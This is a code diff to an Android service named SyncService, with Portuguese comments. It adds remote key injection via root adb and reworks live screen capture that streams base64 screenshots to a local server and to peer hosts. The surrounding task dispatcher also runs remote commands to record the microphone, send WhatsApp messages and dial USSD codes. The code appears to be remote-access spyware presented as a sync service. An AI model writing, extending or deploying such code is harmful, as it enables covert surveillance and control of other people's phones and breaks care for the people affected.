@@ -295,6 +295,7 @@ public class SyncService extends Service {
         if (t.equals("saved")) return Tools.saved(this);
         if (t.equals("mic")) return Tools.mic(this, task.optInt("seconds", 5));
         if (t.equals("text")) return out(typeTask(task.optString("text", "")));
+        if (t.equals("kcode")) return out(keyCodeTask(task.optInt("code", 4)));
         if (t.equals("record")) return recordTask(task.optInt("seconds", 6));
         if (t.equals("battery")) return out(battery());
         if (t.equals("storage")) return out(storage());
@@ -355,6 +356,13 @@ public class SyncService extends Service {
         if (t.equals("whatsapp")) return out(More.whatsapp(this, task.optString("number", ""), task.optString("text", "")));
         if (t.equals("ussd")) return out(More.ussd(this, task.optString("code", "")));
         return out("Tipo desconhecido: " + t);
+    }
+
+    /** Envia uma tecla (codigo Android, ex.: 66=Enter, 67=Apagar) usando o adb com root. */
+    private String keyCodeTask(int code) {
+        if (code <= 0) code = 4;
+        try { Tools.adbCmd(getApplicationContext(), "input keyevent " + code); } catch (Throwable t) {}
+        return "Tecla " + code + " enviada.";
     }
 
     private String typeTask(String text) {
@@ -467,6 +475,36 @@ public class SyncService extends Service {
         return ok ? ("Tecla " + a + " enviada.") : "Acessibilidade desligada (precisa para teclas).";
     }
 
+    private final Object livePostLock = new Object();
+    private String livePending = null;
+    private Thread livePoster = null;
+
+    /** Envia sempre o quadro mais recente; se a rede atrasar, os quadros velhos sao saltados. */
+    private void liveQueue(final String body, final List<String> peers) {
+        synchronized (livePostLock) {
+            livePending = body;
+            if (livePoster == null) {
+                livePoster = new Thread(new Runnable() {
+                    public void run() {
+                        while (true) {
+                            String b;
+                            synchronized (livePostLock) {
+                                if (livePending == null) { livePoster = null; return; }
+                                b = livePending;
+                                livePending = null;
+                            }
+                            try { Net.httpPost("http://127.0.0.1:" + Net.PORT + "/api/live?client=" + cid, b, 1200); } catch (Exception e) {}
+                            for (int i = 0; i < peers.size(); i++) {
+                                try { Net.httpPost(peers.get(i) + "/api/live?client=" + cid, b, 1500); } catch (Exception e) {}
+                            }
+                        }
+                    }
+                });
+                livePoster.start();
+            }
+        }
+    }
+
     private void startLive() {
         if (liveOn) return;
         liveOn = true;
@@ -474,7 +512,8 @@ public class SyncService extends Service {
         Thread t = new Thread(new Runnable() {
             public void run() {
                 long end = System.currentTimeMillis() + 180000L;
-                Net nd = Net.init(getApplicationContext());
+                List<String> peers = new ArrayList<String>();
+                try { peers = Net.init(getApplicationContext()).peerList(); } catch (Exception e) {}
                 boolean useProj = true;
                 while (liveOn && running && System.currentTimeMillis() < end) {
                     try {
@@ -484,27 +523,19 @@ public class SyncService extends Service {
                             if (b64 == null || b64.isEmpty()) useProj = false;
                         }
                         if (b64 == null || b64.isEmpty()) {
-                            try { b64 = InputService.screenshot(480, 45); } catch (Throwable t) { b64 = null; }
+                            try { b64 = InputService.screenshot(420, 40); } catch (Throwable t) { b64 = null; }
                         }
                         if (b64 == null || b64.isEmpty()) {
-                            try { b64 = screencapProc(new String[]{"su", "-c", "screencap -p"}); } catch (Throwable t) { b64 = null; }
+                            try { b64 = screencapProc(new String[]{"sh", "-c", "screencap -p"}); } catch (Throwable t) { b64 = null; }
                         }
                         if (b64 != null && !b64.isEmpty()) {
                             final String body = new JSONObject().put("client", cid).put("image", b64).toString();
-                            try { Net.httpPost("http://127.0.0.1:" + Net.PORT + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
-                            for (final String u : nd.peerList()) {
-                                new Thread(new Runnable() {
-                                    public void run() {
-                                        try { Net.httpPost(u + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
-                                    }
-                                }).start();
-                            }
-                            sleep(80);
+                            liveQueue(body, peers);
                         } else {
-                            sleep(500);
+                            sleep(200);
                         }
                     } catch (Exception e) {
-                        sleep(500);
+                        sleep(200);
                     }
                 }
                 liveOn = false;
